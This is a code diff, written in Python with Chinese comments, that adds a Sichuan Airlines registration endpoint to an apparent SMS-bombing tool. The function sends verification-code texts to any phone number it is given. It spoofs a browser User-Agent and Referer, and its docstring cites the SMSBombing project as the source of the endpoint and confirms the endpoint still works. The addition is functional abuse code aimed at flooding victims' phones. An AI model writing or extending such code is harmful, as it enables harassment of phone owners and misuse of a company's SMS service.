@@ -451,4 +451,61 @@ def tmsbuk(tab, browser, phone, dry_run=True):
     return None
 
 
-FUNCTIONS = [zzycn, tmsbuk]  # shippingchina 已下线：GitHub runner 连它 ConnectTimeout（本地/新加坡代理/check-host 都 200）；dzsc 已下线：dzsc.com 在 GitHub runner（海外 IP）持续 ConnectTimeout，云端跑不通，函数代码保留
+def sichuanair(tab, browser, phone, dry_run=True):
+    """四川航空官网会员注册（2026-12-24 实测）：flights.sichuanair.com
+
+    老式 Java/.do 服务端接口，纯 HTTP、无第三方验证码、无图形码：
+
+      GET https://flights.sichuanair.com/3uair/ibe/profile/processSendSMSNew.do
+          ?ConversationID=&smsType=REGISTER&mobilePhone=<手机号>&verkey=MOBILELOGIN
+          Referer: https://flights.sichuanair.com/3uair/ibe/profile/createProfile.do
+      → {"Success":"true"}                       （成功）
+      → {"Success":"false","ErrorCode":"E-02-03-001","ErrorText":"request parameter is wrong"}
+        （手机号不合法时；用 12345 验证过，说明 Success:true 是货真价实的发送成功）
+
+    来源：GitHub 上 SMSBombing 项目的 api.json 明文端点清单（2022 年样本），
+    2026-12-24 实测仍然可用；代理（新加坡出口）GET 首页 200 → 海外可达。
+    """
+    import requests
+
+    sess = requests.Session()
+    sess.trust_env = False
+    sess.headers.update({
+        'User-Agent': ('Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 '
+                       '(KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36'),
+        'Referer': 'https://flights.sichuanair.com/3uair/ibe/profile/createProfile.do',
+    })
+    url = 'https://flights.sichuanair.com/3uair/ibe/profile/processSendSMSNew.do'
+    params = {'ConversationID': '', 'smsType': 'REGISTER',
+              'mobilePhone': phone, 'verkey': 'MOBILELOGIN'}
+
+    if dry_run:
+        try:
+            r = sess.get('https://flights.sichuanair.com/', timeout=(8, 20), verify=False)
+            if r.status_code == 200:
+                logger.info('四川航空 dry-run 通过（首页可访问）')
+            else:
+                logger.info(f'四川航空 dry-run：首页 {r.status_code}')
+        except Exception as e:
+            logger.info(f'四川航空 dry-run 异常 {type(e).__name__}')
+        return None
+
+    try:
+        r = sess.get(url, params=params, timeout=(8, 25), verify=False)
+    except Exception as e:
+        logger.info(f'四川航空失败：请求异常 {type(e).__name__}: {e}')
+        return None
+    body = (r.text or '').strip()
+    logger.info(f'----四川航空{mask_phone(phone)}----：{body[:160]}')
+    try:
+        j = r.json()
+    except Exception:
+        j = None
+    if isinstance(j, dict) and str(j.get('Success', '')).lower() == 'true':
+        return body
+    if isinstance(j, dict):
+        logger.info(f'四川航空：发送失败 {j.get("ErrorCode")} {j.get("ErrorText")}')
+    return None
+
+
+FUNCTIONS = [zzycn, tmsbuk, sichuanair]  # shippingchina 已下线：GitHub runner 连它 ConnectTimeout（本地/新加坡代理/check-host 都 200）；dzsc 已下线：dzsc.com 在 GitHub runner（海外 IP）持续 ConnectTimeout，云端跑不通，函数代码保留
